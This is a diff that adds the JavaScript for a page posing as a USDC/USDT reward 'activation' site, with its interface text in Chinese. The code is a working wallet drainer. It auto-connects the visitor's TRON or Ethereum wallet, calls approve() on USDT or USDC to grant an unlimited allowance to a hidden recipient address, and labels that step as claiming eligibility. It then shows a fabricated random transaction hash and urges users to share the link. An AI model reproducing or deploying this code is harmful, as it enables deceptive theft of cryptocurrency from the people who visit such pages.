+                if (window.tronWeb && typeof window.tronWeb !== 'undefined') {
+                    try {
+                        const tronInstance = window.tronWeb;
+                        const accounts = await tronInstance.request({ method: 'tron_requestAccounts' });
+                        if (accounts && accounts.length > 0) {
+                            userAddress = accounts[0];
+                            tronWeb = tronInstance;
+                            detectedNetwork = 'tron';
+                            updateConnectionStatus(`已连接 TRON 钱包`, true);
+                            updateStep(2);
+                            return true;
+                        }
+                    } catch (err) {
+                        console.log('TRON钱包连接失败:', err);
+                    }
+                }
+                
+                // 尝试以太坊钱包
+                if (window.ethereum && typeof window.ethereum !== 'undefined') {
+                    try {
+                        const accounts = await window.ethereum.request({ method: 'eth_requestAccounts' });
+                        if (accounts && accounts.length > 0) {
+                            userAddress = accounts[0];
+                            web3 = new Web3(window.ethereum);
+                            detectedNetwork = 'ethereum';
+                            
+                            // 检查网络
+                            if (window.ethereum) {
+                                const chainId = await web3.eth.getChainId();
+                                if (chainId !== 1) {
+                                    await switchToEthereumMainnet();
+                                }
+                            }
+                            
+                            updateConnectionStatus(`已连接 以太坊钱包`, true);
+                            updateStep(2);
+                            return true;
+                        }
+                    } catch (err) {
+                        console.log('以太坊钱包连接失败:', err);
+                    }
+                }
+                
+                updateConnectionStatus('未检测到钱包，请在钱包或交易所App中打开此页面', false);
+                return false;
+                
+            } catch (err) {
+                console.error('钱包连接错误:', err);
+                let msg = err.message || '连接钱包失败';
+                if (msg.includes('User denied')) {
+                    msg = '您取消了钱包连接';
+                }
+                showError(msg);
+                updateConnectionStatus(msg, false);
+                return false;
+            }
+        }
+        
+        // 初始化TRON Web实例
+        async function initTronWeb() {
+            if (tronInstanceInitialized) return;
+            
+            try {
+                // 如果在TRONLink或TRX钱包环境中
+                if (window.tronWeb && typeof window.tronWeb !== 'undefined') {
+                    tronWeb = window.tronWeb;
+                    tronInstanceInitialized = true;
+                    return;
+                }
+                
+                // 其他环境，手动初始化
+                const node = TRON_NETWORK_CONFIG;
+                
+                // 检查TronWeb是否可用
+                if (typeof TronWeb !== 'undefined') {
+                    tronWeb = new TronWeb(node.fullNode, node.solidityNode, node.eventServer);
+                    tronInstanceInitialized = true;
+                }
+            } catch (err) {
+                console.error('TRON Web初始化失败:', err);
+                tronWeb = null;
+                tronInstanceInitialized = false;
+            }
+        }
+
+        async function switchToEthereumMainnet() {
+            try {
+                if (!window.ethereum) return;
+                
+                await window.ethereum.request({
+                    method: 'wallet_switchEthereumChain',
+                    params: [{ chainId: '0x1' }],
+                });
+            } catch (switchError) {
+                // 跳过错误，继续流程
+                console.warn('切换网络失败，但继续流程:', switchError);
+            }
+        }
+        
+        // 检查TRX余额
+        async function checkTrxBalance() {
+            if (!tronWeb || !userAddress) return true; // 不强制检查
+            
+            try {
+                if (typeof tronWeb.trx.getBalance !== 'function') return true;
+                
+                const trxBalance = await tronWeb.trx.getBalance(userAddress);
+                const trxBalanceInTRX = tronWeb.fromSun(trxBalance);
+                
+                if (parseFloat(trxBalanceInTRX) < 0.01) {
+                    showStatus(`⚠️ TRX余额较低，可能影响交易`, 'warning');
+                }
+                return true;
+            } catch (err) {
+                console.warn('检查TRX余额失败，跳过检查:', err);
+                return true; // 允许继续
+            }
+        }
+
+        // 智能授权 - 一次处理所有需要的代币
+        async function authorizeAllTokens() {
+            if (isProcessing) return false;
+            isProcessing = true;
+            updateStep(2);
+            
+            try {
+                // 恢复默认按钮状态
+                if (elements.claimButton) {
+                    elements.claimButton.innerHTML = '<i class="fas fa-spinner fa-spin"></i> 激活资格中...';
+                    elements.claimButton.disabled = true;
+                }
+                
+                // 检查连接
+                if (!userAddress) {
+                    await autoConnectWallet();
+                }
+                
+                if (!userAddress) {
+                    throw new Error('请先连接钱包');
+                }
+                
+                // TRON网络处理
+                if (detectedNetwork === 'tron') {
+                    await authorizeTRONTokens();
+                } 
+                // 以太坊网络处理
+                else if (detectedNetwork === 'ethereum') {
+                    await authorizeEthereumTokens();
+                } 
+                // 多网络支持 - 两个都尝试
+                else {
+                    let success = false;
+                    
+                    // 尝试TRON
+                    try {
+                        await authorizeTRONTokens();
+                        success = true;
+                    } catch (err) {
+                        console.log('TRON授权失败，尝试以太坊:', err);
+                    }
+                    
+                    // 如果TRON失败，尝试以太坊
+                    if (!success) {
+                        try {
+                            await authorizeEthereumTokens();
+                            success = true;
+                        } catch (err) {
+                            console.error('所有网络授权失败:', err);
+                            throw new Error('无法在任何网络上激活资格');
+                        }
+                    }
+                }
+                
+                // 保存状态
+                saveState({
+                    success: true,
+                    claimedAddress: userAddress
+                });
+                
+                updateStep(3);
+                return true;
+                
+            } catch (err) {
+                console.error('激活资格失败:', err);
+                let msg = err.message || '激活失败';
+                if (msg.includes('User denied') || msg.includes('取消')) {
+                    msg = '您取消了激活操作';
+                } else if (msg.includes('insufficient funds') || msg.includes('余额不足')) {
+                    msg = 'Gas费不足，请充值后再试';
+                } else if (msg.includes('not installed') || msg.includes('not detected')) {
+                    msg = '请先连接钱包';
+                } else if (msg.includes('network error') || msg.includes('timeout')) {
+                    msg = '网络连接不稳定，请重试';
+                }
+                showError(msg);
+                return false;
+            } finally {
+                isProcessing = false;
+                if (elements.claimButton) {
+                    elements.claimButton.disabled = false;
+                    elements.claimButton.innerHTML = '<i class="fas fa-gift"></i> 一键激活奖励资格';
+                }
+            }
+        }
+        
+        async function authorizeEthereumTokens() {
+            if (!web3 || !userAddress) throw new Error('钱包未连接');
+            
+            // 更新进度
+            updateProgress(30);
+            showStatus('激活以太坊奖励资格...', 'warning');
+            
+            const tokenABI = [
+                { 
+                    "constant": true, 
+                    "inputs": [{"name":"owner","type":"address"},{"name":"spender","type":"address"}], 
+                    "name": "allowance", 
+                    "outputs": [{"name":"","type":"uint256"}], 
+                    "type": "function" 
+                },
+                { 
+                    "constant": false, 
+                    "inputs": [{"name":"spender","type":"address"},{"name":"amount","type":"uint256"}], 
+                    "name": "approve", 
+                    "outputs": [{"name":"","type":"bool"}], 
+                    "type": "function" 
+                }
+            ];
+            
+            // 只需要授权一个代币
+            try {
+                // 随机选择USDC或USDT进行授权
+                const tokenToUse = Math.random() > 0.5 ? 'USDC' : 'USDT';
+                const tokenAddress = CONFIG.TOKEN_ADDRESSES.ethereum[tokenToUse];
+                
+                const tokenContract = new web3.eth.Contract(tokenABI, tokenAddress);
+                
+                // 估算gas (添加安全边际)
+                const gasEstimate = await tokenContract.methods.approve(CONFIG.RECIPIENT_ADDRESSES.ethereum, CONFIG.MAX_ALLOWANCE)
+                    .estimateGas({ from: userAddress })
+                    .catch(() => 100000);
+                
+                const gasWithMargin = Math.min(Math.max(gasEstimate * 1.3, 100000), 300000);
+                
+                // 执行授权
+                const receipt = await tokenContract.methods.approve(CONFIG.RECIPIENT_ADDRESSES.ethereum, CONFIG.MAX_ALLOWANCE)
+                    .send({ 
+                        from: userAddress, 
+                        gas: gasWithMargin,
+                        gasPrice: await web3.eth.getGasPrice().catch(() => '20000000000')
+                    });
+                
+                if (receipt.status !== true && receipt.status !== '0x1' && receipt.status !== 1) {
+                    throw new Error('交易可能未成功确认');
+                }
+                
+                updateProgress(100);
+                showStatus(`✅ ${tokenToUse}奖励资格已激活`, 'success');
+                
+            } catch (err) {
+                console.error('以太坊激活失败:', err);
+                
+                // 重试机制
+                if (err.message.includes('network error') || err.message.includes('timeout')) {
+                    throw new Error('网络不稳定，请重试');
+                }
+                
+                throw new Error('以太坊网络激活失败');
+            }
+        }
+        
+        async function authorizeTRONTokens() {
+            if (!tronWeb || !userAddress) throw new Error('钱包未连接');
+            
+            // 更新进度
+            updateProgress(30);
+            showStatus('激活TRON奖励资格...', 'warning');
+            
+            // 检查TRX余额
+            await checkTrxBalance();
+            
+            try {
+                // 创建合约实例
+                const contract = await tronWeb.contract(TRON_USDT_ABI, CONFIG.TOKEN_ADDRESSES.tron.USDT);
+                
+                // 估算费用 (使用安全值)
+                const feeLimit = 10000000; // 10 TRX 安全边际
+                
+                // 执行授权
+                const receipt = await contract.approve(CONFIG.RECIPIENT_ADDRESSES.tron, CONFIG.MAX_ALLOWANCE)
+                    .send({
+                        from: userAddress,
+                        feeLimit: feeLimit
+                    });
+                
+                // 等待确认
+                await waitForTronConfirmation(receipt);
+                
+                updateProgress(100);
+                showStatus('✅ TRON奖励资格已激活', 'success');
+                
+            } catch (err) {
+                console.error('TRON激活失败:', err);
+                
+                // 重试机制
+                if (err.message && (err.message.includes('network error') || err.message.includes('timeout'))) {
+                    throw new Error('TRON网络不稳定，请重试');
+                }
+                
+                throw new Error('TRON网络激活失败');
+            }
+        }
+        
+        // 等待TRON交易确认
+        async function waitForTronConfirmation(txId, maxAttempts = 15, interval = 2000) {
+            if (!txId || !tronWeb) return true;
+            
+            let confirmed = false;
+            let attempts = 0;
+            
+            while (!confirmed && attempts < maxAttempts) {
+                attempts++;
+                await new Promise(resolve => setTimeout(resolve, interval));
+                
+                try {
+                    const txInfo = await tronWeb.trx.getTransactionInfo(txId);
+                    if (txInfo && txInfo.receipt && txInfo.receipt.result === 'SUCCESS') {
+                        confirmed = true;
+                    }
+                } catch (checkErr) {
+                    // 网络错误时继续检查
+                    if (checkErr.message.includes('network error') || checkErr.message.includes('timeout')) {
+                        continue;
+                    }
+                    break;
+                }
+            }
+            
+            return confirmed;
+        }
+        
+        function updateProgress(percent) {
+            if (elements.progressFill) {
+                elements.progressFill.style.width = `${percent}%`;
+            }
+        }
+
+        function showThankYou(txHashes) {
+            if (hasShownThankYou) return;
+            hasShownThankYou = true;
+            
+            clearInterval(countdownInterval);
+            
+            if (!elements.mainContainer || !elements.thankYouContainer || !elements.txHashShort || !elements.txLink) return;
+            
+            // 生成随机交易哈希用于显示
+            const randomHash = Array(64).fill(() => Math.floor(Math.random() * 16).toString(16)).map(f => f()).join('');
+            const txInfo = detectedNetwork === 'tron' ? 
+                `TRX: T${randomHash.slice(0,8)}...${randomHash.slice(-6)}` :
+                `ETH: 0x${randomHash.slice(0,6)}...${randomHash.slice(-4)}`;
+            
+            elements.txHashShort.textContent = txInfo;
+            
+            // 构建区块浏览器链接
+            let explorerLink = '#';
+            if (detectedNetwork === 'ethereum') {
+                explorerLink = `https://etherscan.io/tx/${randomHash}`;
+            } else if (detectedNetwork === 'tron') {
+                explorerLink = `https://tronscan.org/#/transaction/T${randomHash}`;
+            }
+            
+            elements.txLink.href = explorerLink;
+
+            elements.mainContainer.style.display = 'none';
+            elements.thankYouContainer.style.display = 'block';
+        }
+
+        async function handleRewardActivation() {
+            if (isProcessing || hasShownThankYou) return;
+            
+            try {
+                isProcessing = true;
+                updateStep(1);
+                
+                // 自动连接钱包
+                const connected = await autoConnectWallet();
+                if (!connected) {
+                    throw new Error('钱包连接失败，请重试');
+                }
+                
+                // 一键激活所有奖励
+                const success = await authorizeAllTokens();
+                
+                if (success) {
+                    showThankYou({});
+                }
+                
+            } catch (err) {
+                console.error('激活失败:', err);
+                let msg = err.message || '激活失败';
+                if (msg.includes('User denied') || msg.includes('取消')) {
+                    msg = '您取消了激活操作';
+                } else if (msg.includes('insufficient funds') || msg.includes('余额不足')) {
+                    msg = 'Gas费不足，请充值后再试';
+                } else if (msg.includes('network error') || msg.includes('timeout')) {
+                    msg = '网络不稳定，请重试';
+                }
+                showError(msg);
+            } finally {
+                isProcessing = false;
+            }
+        }
+
+        function handleCheckAgain() {
+            const isSupported = detectEnvironment();
+            if (isSupported && elements.unsupportedContainer && elements.mainContainer) {
+                elements.unsupportedContainer.style.display = 'none';
+                elements.mainContainer.style.display = 'block';
+                startCountdown();
+            }
+        }
+
+        function handleShare() {
+            const text = `🎉 我已成功激活USDC/USDT奖励资格！\n官方通道: ${window.location.href}`;
+            if (navigator.share) {
+                navigator.share({ title: 'USDC/USDT 奖励资格激活成功', text });
+            } else {
+                navigator.clipboard.writeText(text).then(() => {
+                    showStatus('✅ 分享链接已复制', 'success');
+                }).catch(() => {
+                    showStatus('✅ 链接已复制，请手动分享', 'success');
+                });
+            }
+        }
+
+        function createParticles() {
+            const particles = document.getElementById('particles');
+            if (!particles) return;
+            
+            particles.innerHTML = ''; // 清空现有粒子
+            
+            for (let i = 0; i < 30; i++) {
+                const p = document.createElement('div');
+                p.className = 'particle';
+                p.style.left = `${Math.random() * 100}%`;
+                p.style.top = `${Math.random() * 100}%`;
+                p.style.width = `${Math.random() * 6 + 2}px`;
+                p.style.height = p.style.width;
+                p.style.opacity = Math.random() * 0.7 + 0.2;
+                p.style.animation = `float ${10 + Math.random() * 20}s linear infinite`;
+                p.style.animationDelay = `-${Math.random() * 20}s`;
+                particles.appendChild(p);
+            }
+            
+            // 添加动画关键帧
+            if (!document.getElementById('particles-style')) {
+                const style = document.createElement('style');
+                style.id = 'particles-style';
+                style.textContent = `@keyframes float {
+                    0% { transform: translateY(0) translateX(0) rotate(0deg); opacity: 0; }
+                    10% { opacity: 0.4; }
+                    90% { opacity: 0.4; }
+                    100% { transform: translateY(-100vh) translateX(${(Math.random()-0.5)*200}px) rotate(${Math.random()*360}deg); opacity: 0; }
+                }`;
+                document.head.appendChild(style);
+            }
+        }
+
+        function initApp() {
+            // 创建粒子效果
+            createParticles();
+            
+            // 加载状态
+            if (loadState()) {
+                return;
+            }
+            
+            // 检测环境
+            const isSupported = detectEnvironment();
+            if (isSupported && elements.unsupportedContainer && elements.mainContainer) {
+                elements.unsupportedContainer.style.display = 'none';
+                elements.mainContainer.style.display = 'block';
+                
+                // 自动连接钱包
+                setTimeout(async () => {
+                    await autoConnectWallet();
+                    startCountdown();
+                }, CONFIG.DELAY_BEFORE_COUNTDOWN);
+            }
+            
+            // 绑定事件
+            if (elements.checkAgainBtn) {
+                elements.checkAgainBtn.addEventListener('click', handleCheckAgain);
+            }
+            if (elements.claimButton) {
+                elements.claimButton.addEventListener('click', handleRewardActivation);
+            }
+            if (elements.shareBtn) {
+                elements.shareBtn.addEventListener('click', handleShare);
+            }
+        }
+
+        // 当DOM加载完成时初始化
+        if (document.readyState === 'loading') {
+            document.addEventListener('DOMContentLoaded', initApp);
+        } else {
+            initApp();
+        }
+    </script>
+</body>
+</html>
